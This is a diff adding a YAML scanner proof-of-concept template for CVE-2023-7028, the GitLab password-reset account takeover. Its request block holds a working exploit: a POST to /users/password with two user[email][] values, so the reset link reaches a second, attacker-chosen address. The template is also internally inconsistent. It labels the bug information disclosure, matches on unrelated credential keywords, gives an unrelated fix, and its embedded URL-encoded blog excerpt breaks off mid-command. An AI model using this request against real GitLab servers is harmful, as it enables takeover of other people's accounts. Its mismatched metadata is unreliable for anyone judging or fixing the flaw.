@@ -1,0 +1,165 @@
+Id:
+VulnIde: 'vuln-Tss-19731'
+Name: 'CVE-2023-7028 GitLab Account Takeover漏洞分析'
+CVEId: 'CVE-2023-7028'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/users/password'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:121.0) Gecko/20100101 Firefox/121.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Referer: http://192.168.59.211/users/password/new
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      authenticity_token=f5QX5M91ZRP8-AfaC9G0xBLeOJflvQnB1G7-hZcbtd02t1-TXduqcTgC3dDfWyVqX7ik_aXAcq3fgK02gN01bg&user%5Bemail%5D%5B%5D=xxx@gmail.com&user%5Bemail%5D%5B%5D=aaa@gmail.com
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2023-7028 GitLab Account Takeover漏洞分析
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE-2023-7028 GitLab Account Takeover漏洞分析%3C/h1%3E
+  %3Cp%3E原创 chestnut 闲聊趣说 2024-01-14 10:45%3C/p%3E
+  %3Ch3%3E前言%3C/h3%3E
+  %3Cp%3E没学过ruby代码，其语法和C like语言差的很多，只能通过AI辅助分析，大概也看懂了，喜欢这个文章的话点个赞支持一下。%3C/p%3E
+  %3Ch3%3E%3C/h3%3E
+  %3Ch3%3E基本信息%3C/h3%3E
+  %3Cp%3EGitlab中可以通过重置密码接口发送恶意请求，当已知注册邮箱且开启邮箱登录时，攻击者可以获取到重置密码链接，从而重置目标账号密码，接管目标账号。%3C/p%3E
+  %3Ch4%3E指纹%3C/h4%3E
+  %3Cp%3Ehunter%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E%3C/pre%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eweb.title="GitLab"
+  %3C/pre%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E
+  %3C/pre%3E
+  %3Ch3%3E影响版本%3C/h3%3E
+  %3Cul%3E
+  %3Cli%3E
+  %3Cp%3E16.1 to 16.1.5%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3E16.2 to 16.2.8%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3E16.3 to 16.3.6%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3E16.4 to 16.4.4%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3E16.5 to 16.5.5%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3E16.6 to 16.6.3%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3E16.7 to 16.7.1%3C/p%3E
+  %3C/li%3E
+  %3C/ul%3E
+  %3Ch3%3E%3C/h3%3E
+  %3Ch3%3E环境搭建%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker pull gitlab/gitlab-ce:16.1.0-ce.0
+  docker run -d -p 443:443 -p 80:80 -p 222:22 --name gitlab --restart always -v /home/gitlab/config:/etc/gitlab -v /home/gitlab/logs:/var/lo
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-51457）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=151457
+  https://github.com/gelusus/wxvl
+  https://github.com/heartcombo/devise/blob/main/lib/devise/models/recoverable.rb
+  https://about.gitlab.com/releases/2024/01/11/critical-security-release-gitlab-16-7-2-released/
+  https://about.gitlab.com/releases/2024/01/11/critical-security-release-gitlab-16-7-2-released/%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2023-7028 GitLab Account Takeover漏洞分析
+    Description: |
+      【语料描述】CVE-2023-7028 GitLab Account Takeover漏洞分析
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE-2023-7028 GitLab Account Takeover漏洞分析%3C/h1%3E
+      %3Cp%3E原创 chestnut 闲聊趣说 2024-01-14 10:45%3C/p%3E
+      %3Ch3%3E前言%3C/h3%3E
+      %3Cp%3E没学过ruby代码，其语法和C like语言差的很多，只能通过AI辅助分析，大概也看懂了，喜欢这个文章的话点个赞支持一下。%3C/p%3E
+      %3Ch3%3E%3C/h3%3E
+      %3Ch3%3E基本信息%3C/h3%3E
+      %3Cp%3EGitlab中可以通过重置密码接口发送恶意请求，当已知注册邮箱且开启邮箱登录时，攻击者可以获取到重置密码链接，从而重置目标账号密码，接管目标账号。%3C/p%3E
+      %3Ch4%3E指纹%3C/h4%3E
+      %3Cp%3Ehunter%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E%3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eweb.title="GitLab"
+      %3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E
+      %3C/pre%3E
+      %3Ch3%3E影响版本%3C/h3%3E
+      %3Cul%3E
+      %3Cli%3E
+      %3Cp%3E16.1 to 16.1.5%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3E16.2 to 16.2.8%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3E16.3 to 16.3.6%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3E16.4 to 16.4.4%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3E16.5 to 16.5.5%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3E16.6 to 16.6.3%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3E16.7 to 16.7.1%3C/p%3E
+      %3C/li%3E
+      %3C/ul%3E
+      %3Ch3%3E%3C/h3%3E
+      %3Ch3%3E环境搭建%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker pull gitlab/gitlab-ce:16.1.0-ce.0
+      docker run -d -p 443:443 -p 80:80 -p 222:22 --name gitlab --restart always -v /home/gitlab/config:/etc/gitlab -v /home/gitlab/logs:/var/lo
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-51457）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-51457)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-51457). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
